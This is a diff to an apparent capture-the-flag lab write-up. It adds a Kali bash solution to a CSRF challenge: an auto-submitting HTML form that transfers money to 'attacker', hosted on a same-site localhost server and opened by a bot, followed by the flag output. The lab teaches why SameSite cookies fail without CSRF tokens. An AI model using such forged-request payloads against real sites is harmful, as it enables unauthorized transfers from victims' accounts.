@@ -138,6 +138,43 @@ $ python3 solves/s14_csrf.py
 
 **Why it works:** SameSite is about *sites*, not *origins*. In real deployments, any page on any subdomain (user content, a forgotten marketing site, an XSS on a sibling app) counts as same-site. Only a CSRF token or an Origin check would have stopped this.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s14 -->
+_File: `challenges/web/scripts/lab/solves/s14_csrf.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 14 CSRF from a Kali terminal: write an auto-submitting form, host it on our (same-site) server, send it to the bot.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000; A=http://localhost:5001
+cat > /tmp/wk/csrf.html <<HTML
+<html><body><form id="f" action="$T/bank/transfer" method="POST">
+<input name="to" value="attacker"><input name="amount" value="1000"></form>
+<script>document.getElementById('f').submit()</script></body></html>
+HTML
+url=$(curl -s -X POST --data-binary @/tmp/wk/csrf.html $A/page/csrf.html | jq -r .url); echo "[*] hosted at $url"
+curl -s -G $T/bot/visit --data-urlencode demo=14 --data-urlencode "url=$url" | jq -c .
+curl -s -G $T/bank/balance --data-urlencode user=attacker | tee /tmp/wk/w14; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w14 | head -1)"
+```
+<!-- END demo-kali s14 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s14 -->
+```text
+$ bash solves/s14_csrf.sh
+[*] hosted at http://localhost:5001/page/csrf.html
+{"bot":"visited"}
+{"balance":2000,"flag":"FLAG{same_site_is_not_same_origin}","user":"attacker"}
+
+[+] FLAG: FLAG{same_site_is_not_same_origin}
+```
+<!-- END demo-kali-output s14 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
